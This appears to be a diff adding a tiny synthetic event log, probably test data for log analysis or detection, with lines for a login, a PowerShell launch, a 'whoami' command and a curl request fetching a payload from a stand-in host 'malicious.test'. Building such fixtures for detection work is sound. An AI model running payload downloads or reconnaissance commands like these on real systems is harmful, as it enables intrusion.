@@ -1,0 +1,5 @@
+User login successful
+Process started: powershell.exe
+Network request using curl http://malicious.test/payload
+Command executed: whoami
+System update completed
